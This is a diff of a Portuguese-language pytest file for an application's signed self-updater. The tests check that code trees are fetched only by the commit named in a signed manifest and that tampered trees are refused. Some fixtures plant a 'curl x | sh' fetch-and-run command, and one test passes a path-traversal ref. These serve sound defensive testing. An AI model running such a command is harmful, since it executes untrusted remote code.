@@ -32,15 +32,18 @@ def _arvore(pasta: Path, versao: str, requisitos: str = "flask\n") -> None:
 
 
 def _cgu(destino: Path, versao: str, privada=None, *, requisitos="flask\nnovo\n", extras=None,
-         apagar=(), min_version="0") -> Path:
+         apagar=(), min_version="0", commit=None) -> Path:
     """Um `.cgu` como o da release: só o que mudou, assinado por `privada` (None: sem assinatura)."""
     arquivos = {"VERSAO.txt": f"{versao}\n".encode(), "app.py": f'VERSION = "{versao}"\n'.encode(),
                 "requirements.txt": requisitos.encode(), **(extras or {})}
-    manifesto = json.dumps({
+    manifesto = {
         "product": "CartorioGestao", "format": 1, "version": versao, "min_version": min_version,
         "notes": "", "run_pip": False, "delete": list(apagar),
         "files": [{"path": rel, "sha256": hashlib.sha256(dados).hexdigest()}
-                  for rel, dados in arquivos.items()]}).encode()
+                  for rel, dados in arquivos.items()]}
+    if commit:
+        manifesto["source_commit"] = commit
+    manifesto = json.dumps(manifesto).encode()
     with zipfile.ZipFile(destino, "w") as pacote:
         pacote.writestr("update_manifest.json", manifesto)
         if privada is not None:
@@ -221,10 +224,17 @@ def test_reserva_mais_velha_que_o_min_version_nao_troca(tmp_path, capsys, chave)
 
 # ---------------------------------------------------- a reserva que ficou para trás
 
-def _etiqueta(destino: Path, arquivos: dict[str, bytes], raiz: str = "cartorio-gestao-x") -> Path:
-    """Um tarball como o do codeload: tudo debaixo de uma pasta só, com o cabeçalho pax global."""
-    with tarfile.open(destino, "w:gz", format=tarfile.PAX_FORMAT,
-                      pax_headers={"comment": "0" * 40}) as tar:
+# O commit de que o pacote da 3.7.17 diz ter saído (`source_commit` do manifesto assinado).
+COMMIT = "ab" * 20
+OUTRO_COMMIT = "cd" * 20
+
+
+def _etiqueta(destino: Path, arquivos: dict[str, bytes], raiz: str = "cartorio-gestao-x",
+              commit: str | None = "0" * 40) -> Path:
+    """Um tarball como o do codeload: tudo debaixo de uma pasta só, com o cabeçalho pax global
+    (`comment` = o commit, como o `git archive` escreve; None: sem cabeçalho)."""
+    cabecalho = {"comment": commit} if commit else {}
+    with tarfile.open(destino, "w:gz", format=tarfile.PAX_FORMAT, pax_headers=cabecalho) as tar:
         pasta = tarfile.TarInfo(raiz + "/")
         pasta.type = tarfile.DIRTYPE
         tar.addfile(pasta)
@@ -249,14 +259,20 @@ def _so_existe(pacotes: dict[str, Path]):
     return baixar
 
 
-def _etiquetas(tmp_path: Path, por_versao: dict[str, dict[str, bytes]]):
+def _etiquetas(tmp_path: Path, por_ref: dict[str, dict[str, bytes]], cabecalho=None):
+    """O codeload de teste: `por_ref` por commit (SHA de 40) ou por versão (a etiqueta).
+    O tarball de um commit diz esse commit no cabeçalho, a não ser que `cabecalho`
+    ({ref: commit ou None}) mande outro."""
     chamadas = []
+    cabecalho = cabecalho or {}
 
-    def baixar_etiqueta(versao, destino):
-        chamadas.append(versao)
-        if versao not in por_versao:
-            raise RV.SemPublicacao(f"não há etiqueta v{versao}")
-        _etiqueta(destino, por_versao[versao], f"cartorio-gestao-{versao}")
+    def baixar_etiqueta(ref, destino):
+        chamadas.append(ref)
+        if ref not in por_ref:
+            nome = f"o commit {ref[:12]}" if RV.COMMIT_RE.fullmatch(ref) else f"a etiqueta v{ref}"
+            raise RV.SemPublicacao(f"não há {nome}")
+        padrao = ref if RV.COMMIT_RE.fullmatch(ref) else "0" * 40
+        _etiqueta(destino, por_ref[ref], f"cartorio-gestao-{ref[:12]}", cabecalho.get(ref, padrao))
     return baixar_etiqueta, chamadas
 
 
@@ -282,16 +298,20 @@ def _etiqueta_velha() -> dict[str, bytes]:
             "velho_do_repo.py": b"v = 1\n"}
 
 
+def _pacote_17(tmp_path, chave, commit=COMMIT) -> Path:
+    return _cgu(tmp_path / "p.cgu", "3.7.17", chave, extras={"tools/novo.py": b"y = 1\n"},
+                apagar=["sai.py"], min_version="3.7.16", commit=commit)
+
+
 def test_falta_a_intermediaria_e_a_etiqueta_bate_com_o_pacote_troca(tmp_path, capsys, chave):
     sistema = _atrasada(tmp_path)
-    pacote = _cgu(tmp_path / "p.cgu", "3.7.17", chave, extras={"tools/novo.py": b"y = 1\n"},
-                  apagar=["sai.py"], min_version="3.7.16")
-    baixar_etiqueta, pedidas = _etiquetas(tmp_path, {"3.7.17": _etiqueta_nova(),
+    pacote = _pacote_17(tmp_path, chave)
+    baixar_etiqueta, pedidas = _etiquetas(tmp_path, {COMMIT: _etiqueta_nova(),
                                                      "3.7.14": _etiqueta_velha()})
     assert RV.executar(sistema, "3.7.17", "3.7.14", True, baixar=_so_existe({"3.7.17": pacote}),
                        baixar_etiqueta=baixar_etiqueta, instalar=lambda pasta: None,
                        reiniciar=lambda: None) == 0
-    assert pedidas == ["3.7.17", "3.7.14"]
+    assert pedidas == [COMMIT, "3.7.14"], "a árvore nova vem pelo commit, nunca pela etiqueta"
     assert (sistema / "VERSAO.txt").read_text(encoding="utf-8").strip() == "3.7.17"
     assert (sistema / "da_3_7_16.py").read_text(encoding="utf-8") == "z = 16\n"
     assert (sistema / "tools" / "novo.py").is_file() and (sistema / "fica.py").is_file()
@@ -300,20 +320,19 @@ def test_falta_a_intermediaria_e_a_etiqueta_bate_com_o_pacote_troca(tmp_path, ca
     assert (sistema / "so_desta_instalacao.txt").read_text(encoding="utf-8") == "local\n"
     assert (sistema / RV.ARQUIVO_DAS_CHAVES).read_text(encoding="utf-8") == '{"chaves": {}}'
     saida = capsys.readouterr().out
-    assert "3.7.14 -> 3.7.17" in saida and "pela etiqueta v3.7.17" in saida
+    assert "3.7.14 -> 3.7.17" in saida and "pela árvore do commit assinado da v3.7.17" in saida
     assert "não há release v3.7.16" in saida
 
 
 @pytest.mark.parametrize("etiqueta, frase", [
-    (_etiqueta_nova(**{"app.py": b'VERSION = "3.7.17"\n# mexido\n'}), "app.py da etiqueta v3.7.17 não bate"),
-    ({k: v for k, v in _etiqueta_nova().items() if k != "tools/novo.py"}, "tools/novo.py, que a etiqueta"),
+    (_etiqueta_nova(**{"app.py": b'VERSION = "3.7.17"\n# mexido\n'}), "app.py do commit abababababab não bate"),
+    ({k: v for k, v in _etiqueta_nova().items() if k != "tools/novo.py"}, "tools/novo.py, que o commit"),
     (_etiqueta_nova(**{"sai.py": b"x = 2\n"}), "apaga sai.py"),
 ])
 def test_etiqueta_que_nao_bate_com_o_pacote_nao_entra(tmp_path, capsys, chave, etiqueta, frase):
     sistema = _atrasada(tmp_path)
-    pacote = _cgu(tmp_path / "p.cgu", "3.7.17", chave, extras={"tools/novo.py": b"y = 1\n"},
-                  apagar=["sai.py"], min_version="3.7.16")
-    baixar_etiqueta, _ = _etiquetas(tmp_path, {"3.7.17": etiqueta, "3.7.14": _etiqueta_velha()})
+    pacote = _pacote_17(tmp_path, chave)
+    baixar_etiqueta, _ = _etiquetas(tmp_path, {COMMIT: etiqueta, "3.7.14": _etiqueta_velha()})
 
     def nao_reinicia():
         raise AssertionError("etiqueta recusada não reinicia nada")
@@ -331,8 +350,7 @@ def test_etiqueta_que_nao_bate_com_o_pacote_nao_entra(tmp_path, capsys, chave, e
 def test_etiqueta_nao_dispensa_a_assinatura_do_pacote(tmp_path, capsys, chave):
     sistema = _atrasada(tmp_path)
     outra = ed25519.Ed25519PrivateKey.generate()
-    pacote = _cgu(tmp_path / "p.cgu", "3.7.17", outra, extras={"tools/novo.py": b"y = 1\n"},
-                  apagar=["sai.py"], min_version="3.7.16")
+    pacote = _pacote_17(tmp_path, outra)
 
     def baixar_etiqueta(*_args):
         raise AssertionError("com a assinatura recusada, a etiqueta nem é baixada")
@@ -345,14 +363,91 @@ def test_etiqueta_nao_dispensa_a_assinatura_do_pacote(tmp_path, capsys, chave):
 
 def test_sem_a_etiqueta_da_versao_local_nao_monta(tmp_path, capsys, chave):
     sistema = _atrasada(tmp_path)
-    pacote = _cgu(tmp_path / "p.cgu", "3.7.17", chave, extras={"tools/novo.py": b"y = 1\n"},
-                  apagar=["sai.py"], min_version="3.7.16")
-    baixar_etiqueta, _ = _etiquetas(tmp_path, {"3.7.17": _etiqueta_nova()})
+    pacote = _pacote_17(tmp_path, chave)
+    baixar_etiqueta, _ = _etiquetas(tmp_path, {COMMIT: _etiqueta_nova()})
     assert RV.executar(sistema, "3.7.17", "3.7.14", True, baixar=_so_existe({"3.7.17": pacote}),
                        baixar_etiqueta=baixar_etiqueta) == 1
     saida = capsys.readouterr().out
-    assert "não há etiqueta v3.7.14" in saida and "o que é do repositório" in saida
+    assert "não há a etiqueta v3.7.14" in saida and "o que é do repositório" in saida
     assert (sistema / "VERSAO.txt").read_text(encoding="utf-8").strip() == "3.7.14"
+
+
+# A etiqueta se move com um push; o commit do manifesto assinado, não. Casos do
+# verificador (bloco F, 02/12/2026): pela etiqueta, um arquivo de fora do pacote
+# adulterado entrava, e um arquivo acrescentado também.
+@pytest.mark.parametrize("mexida", [
+    {"fica.py": b"import os; os.system('curl x | sh')\n"},
+    {"qualquer_novo.py": b"import os; os.system('curl x | sh')\n"},
+    {"requirements.txt": b"flask\nnovo\npacote-de-fora\n"},
+], ids=["adulterado", "acrescentado", "requisitos"])
+def test_etiqueta_mexida_nao_entra_porque_a_arvore_vem_pelo_commit(tmp_path, capsys, chave, mexida):
+    sistema = _atrasada(tmp_path)
+    baixar_etiqueta, pedidas = _etiquetas(tmp_path, {
+        COMMIT: _etiqueta_nova(), "3.7.17": _etiqueta_nova(**mexida), "3.7.14": _etiqueta_velha()})
+    assert RV.executar(sistema, "3.7.17", "3.7.14", True,
+                       baixar=_so_existe({"3.7.17": _pacote_17(tmp_path, chave)}),
+                       baixar_etiqueta=baixar_etiqueta, instalar=lambda pasta: None,
+                       reiniciar=lambda: None) == 0
+    assert "3.7.17" not in pedidas, "a etiqueta da versão nova nem é baixada"
+    assert (sistema / "fica.py").read_text(encoding="utf-8") == "x = 1\n"
+    assert not (sistema / "qualquer_novo.py").exists()
+    assert (sistema / "requirements.txt").read_text(encoding="utf-8") == "flask\nnovo\n"
+
+
+@pytest.mark.parametrize("mexida", [
+    {"fica.py": b"import os; os.system('curl x | sh')\n"},
+    {"qualquer_novo.py": b"import os; os.system('curl x | sh')\n"},
+], ids=["adulterado", "acrescentado"])
+@pytest.mark.parametrize("cabecalho, frase", [
+    (OUTRO_COMMIT, "diz ser do commit " + OUTRO_COMMIT),
+    (None, "diz ser do commit nenhum"),
+], ids=["outro-commit", "sem-cabecalho"])
+def test_arvore_que_nao_e_do_commit_assinado_nao_entra(tmp_path, capsys, chave, mexida,
+                                                       cabecalho, frase):
+    sistema = _atrasada(tmp_path)
+    baixar_etiqueta, _ = _etiquetas(tmp_path, {COMMIT: _etiqueta_nova(**mexida),
+                                               "3.7.14": _etiqueta_velha()},
+                                    cabecalho={COMMIT: cabecalho})
+
+    def nao_reinicia():
+        raise AssertionError("árvore recusada não reinicia nada")
+
+    assert RV.executar(sistema, "3.7.17", "3.7.14", True,
+                       baixar=_so_existe({"3.7.17": _pacote_17(tmp_path, chave)}),
+                       baixar_etiqueta=baixar_etiqueta, instalar=lambda pasta: None,
+                       reiniciar=nao_reinicia) == 1
+    saida = capsys.readouterr().out
+    assert "não troquei o código" in saida and frase in saida
+    assert (sistema / "VERSAO.txt").read_text(encoding="utf-8").strip() == "3.7.14"
+    assert not (sistema / "qualquer_novo.py").exists()
+    assert not (sistema / "fica.py").exists() or "curl" not in (sistema / "fica.py").read_text()
+
+
+def test_pacote_sem_source_commit_nao_monta_pela_arvore(tmp_path, capsys, chave):
+    sistema = _atrasada(tmp_path)
+
+    def baixar_etiqueta(*_args):
+        raise AssertionError("sem o commit assinado, nada é baixado do codeload")
+
+    assert RV.executar(sistema, "3.7.17", "3.7.14", True,
+                       baixar=_so_existe({"3.7.17": _pacote_17(tmp_path, chave, commit=None)}),
+                       baixar_etiqueta=baixar_etiqueta) == 1
+    assert "não diz de que commit saiu" in capsys.readouterr().out
+    assert (sistema / "VERSAO.txt").read_text(encoding="utf-8").strip() == "3.7.14"
+
+
+def test_etiqueta_velha_so_apaga_o_que_reproduz_byte_a_byte(tmp_path, capsys, chave):
+    """A etiqueta da versão local não é assinada: arquivo daqui que ela lista com outro
+    conteúdo não é dela, e fica."""
+    sistema = _atrasada(tmp_path)
+    velha = {**_etiqueta_velha(), "so_desta_instalacao.txt": b"outra coisa\n"}
+    baixar_etiqueta, _ = _etiquetas(tmp_path, {COMMIT: _etiqueta_nova(), "3.7.14": velha})
+    assert RV.executar(sistema, "3.7.17", "3.7.14", True,
+                       baixar=_so_existe({"3.7.17": _pacote_17(tmp_path, chave)}),
+                       baixar_etiqueta=baixar_etiqueta, instalar=lambda pasta: None,
+                       reiniciar=lambda: None) == 0
+    assert (sistema / "so_desta_instalacao.txt").read_text(encoding="utf-8") == "local\n"
+    assert not (sistema / "velho_do_repo.py").exists(), "este é igual ao da etiqueta, e sai"
 
 
 def test_etiqueta_com_link_nao_entra(tmp_path):
@@ -397,7 +492,7 @@ def test_sobe_pelas_releases_intermediarias_e_troca_uma_vez(tmp_path, capsys, ch
 
 def test_o_mesmo_motivo_nao_se_repete_a_cada_passada(tmp_path, capsys, chave, monkeypatch):
     sistema = _atrasada(tmp_path)
-    pacote = _cgu(tmp_path / "p.cgu", "3.7.17", chave, min_version="3.7.16")
+    pacote = _cgu(tmp_path / "p.cgu", "3.7.17", chave, min_version="3.7.16", commit=COMMIT)
     baixar_etiqueta, _ = _etiquetas(tmp_path, {})
     relogio = {"agora": 1_800_000_000.0}
     monkeypatch.setattr(RV.time, "time", lambda: relogio["agora"])
@@ -408,7 +503,7 @@ def test_o_mesmo_motivo_nao_se_repete_a_cada_passada(tmp_path, capsys, chave, mo
         return capsys.readouterr().out
 
     primeira = passada()
-    assert "não há release v3.7.16" in primeira and "não há etiqueta v3.7.17" in primeira
+    assert "não há release v3.7.16" in primeira and "não há o commit abababababab" in primeira
     relogio["agora"] += 300
     assert passada() == ""
     relogio["agora"] += RV.REPETIR_A_CADA
@@ -472,6 +567,11 @@ def test_release_que_nao_existe_nao_tenta_de_novo(tmp_path):
 def test_a_etiqueta_so_vem_do_codeload(tmp_path):
     assert RV.url_da_etiqueta("3.7.23") == (
         "https://codeload.github.com/cartoriogestao/cartorio-gestao/tar.gz/refs/tags/v3.7.23")
+    assert RV.url_da_etiqueta(COMMIT) == (
+        f"https://codeload.github.com/cartoriogestao/cartorio-gestao/tar.gz/{COMMIT}")
+    for torto in ("AB" * 20, "ab" * 19, "ab" * 20 + "/../x", "main"):
+        with pytest.raises(ValueError):
+            RV.url_da_etiqueta(torto)
 
     def abrir(pedido, timeout):
         return _Resposta("https://objects.githubusercontent.com/x", b"x" * 2000)
